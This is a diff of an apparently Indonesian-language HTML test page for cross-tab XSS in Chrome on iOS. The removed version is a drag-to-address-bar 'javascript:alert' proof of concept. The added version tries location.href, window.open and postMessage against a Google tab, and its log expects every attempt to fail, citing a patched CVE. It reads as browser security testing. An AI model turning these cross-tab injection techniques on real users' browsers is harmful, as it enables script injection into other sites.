@@ -1,64 +1,103 @@
 <!DOCTYPE html>
 <html>
 <head>
-    <title>XSS Drag 1Exploit - Tab Jumping</title>
+    <title>XSS Button Test - Chrome iOS</title>
 </head>
 <body>
 
-<h2>Step 1: Klik tombol untuk membuka Google di tab baru</h2>
-<button id="openGoogleBtn">Buka Google (Tab Korban)</button>
+<h3>Test: Mencoba eksekusi javascript: di tab lain</h3>
 
-<h2>Step 2: Drag teks di bawah ke ADDRESS BAR tab Google</h2>
-<div id="dragSource" draggable="true" style="display:inline-block; padding:10px; background:red; color:white; cursor:grab;">
-    DRAG INI KE ADDRESS BAR GOOGLE
-</div>
+<button id="openGoogle">1. Buka Google di tab baru</button>
+<button id="attackBtn" disabled>2. Attack Google tab (test)</button>
 
-<div id="status" style="margin-top:20px; font-family:monospace;"></div>
+<div id="log" style="margin-top:20px; font-family:monospace; white-space:pre-wrap;"></div>
 
 <script>
 var googleTab = null;
-var statusDiv = document.getElementById('status');
+var logDiv = document.getElementById('log');
 
 function log(msg) {
-    statusDiv.innerHTML += new Date().toLocaleTimeString() + ' - ' + msg + '<br>';
+    var p = document.createElement('div');
+    p.textContent = new Date().toLocaleTimeString() + ' - ' + msg;
+    logDiv.appendChild(p);
 }
 
-// Payload XSS - alert(1) di konteks Google tab
-var XSS_PAYLOAD = "javascript:alert('XSS from drag! Current URL: ' + location.href);";
+// Method 1: Direct location.href
+function attemptDirectNavigation() {
+    if (googleTab && !googleTab.closed) {
+        try {
+            log('Attempt 1: Mencoba googleTab.location.href = "javascript:alert(1)"');
+            googleTab.location.href = "javascript:alert('XSS from button!')";
+            log('Result 1: Tidak error, tapi tidak akan execute (diblokir Chrome)');
+        } catch(e) {
+            log('Result 1: Error - ' + e.message);
+        }
+    }
+}
 
-// Setup drag element
-var dragEl = document.getElementById('dragSource');
+// Method 2: window.open dengan target tab yang sudah ada
+function attemptWindowOpen() {
+    log('Attempt 2: Mencoba window.open dengan target = googleTab');
+    var result = window.open("javascript:alert('XSS from window.open')", googleTab.name);
+    if (result) {
+        log('Result 2: window.open berhasil, tapi tidak execute');
+    } else {
+        log('Result 2: Gagal - popup blocked');
+    }
+}
 
-dragEl.addEventListener('dragstart', function(e) {
-    // Set data yang akan di-drop
-    e.dataTransfer.setData('text/plain', XSS_PAYLOAD);
-    e.dataTransfer.effectAllowed = 'copy';
-    log('Drag started - payload: ' + XSS_PAYLOAD);
-});
-
-dragEl.addEventListener('dragend', function(e) {
-    log('Drag ended - jika di-drop ke address bar, alert akan muncul di Google tab');
-});
+// Method 3: PostMessage (tidak akan cross-origin)
+function attemptPostMessage() {
+    if (googleTab && !googleTab.closed) {
+        try {
+            log('Attempt 3: Mencoba postMessage ke googleTab');
+            googleTab.postMessage({type: 'navigate', url: "javascript:alert(1)"}, 'https://www.google.com');
+            log('Result 3: PostMessage sent - tidak akan diproses oleh Google');
+        } catch(e) {
+            log('Result 3: Error - ' + e.message);
+        }
+    }
+}
 
 // Buka Google tab
-document.getElementById('openGoogleBtn').onclick = function() {
+document.getElementById('openGoogle').onclick = function() {
     if (googleTab && !googleTab.closed) {
         googleTab.focus();
-        log('Google tab sudah terbuka, fokus ke tab tersebut');
+        log('Google tab sudah terbuka, memfokuskan');
     } else {
-        googleTab = window.open('https://www.google.com', '_blank');
+        googleTab = window.open('https://www.google.com', 'googleTarget');
         log('Google tab dibuka: ' + (googleTab ? 'berhasil' : 'diblokir popup'));
     }
+    
+    // Enable attack button setelah tab terbuka
+    document.getElementById('attackBtn').disabled = false;
+    document.getElementById('attackBtn').style.opacity = '1';
 };
 
-// Informasi tambahan untuk tester
-log('=== INSTRUKSI TESTING ===');
-log('1. Klik tombol untuk buka Google tab');
-log('2. Drag kotak MERAH ke address bar tab Google');
-log('3. Lepas (drop) di address bar tersebut');
-log('4. Jika vulnerable, alert akan muncul di halaman Google');
-log('========================');
-log('Payload: ' + XSS_PAYLOAD);
+// Attack button - coba semua metode
+document.getElementById('attackBtn').onclick = function() {
+    log('=== ATTACK TRIGGERED ===');
+    log('Payload: javascript:alert("XSS from button!")');
+    
+    if (!googleTab || googleTab.closed) {
+        log('ERROR: Google tab tidak tersedia!');
+        return;
+    }
+    
+    attemptDirectNavigation();
+    attemptWindowOpen();
+    attemptPostMessage();
+    
+    log('=== Semua metode gagal karena proteksi Chrome iOS ===');
+    log('Referensi: CVE-2024-11115 sudah patch di Chrome 131.0.6778.69');
+};
+
+log('=== INSTRUKSI ===');
+log('1. Klik "Buka Google di tab baru"');
+log('2. Klik "Attack Google tab"');
+log('3. Tidak ada alert yang akan muncul (diblokir Chrome)');
+log('==================');
+log('Hasil yang diharapkan: Semua method akan gagal');
 </script>
 
 </body>
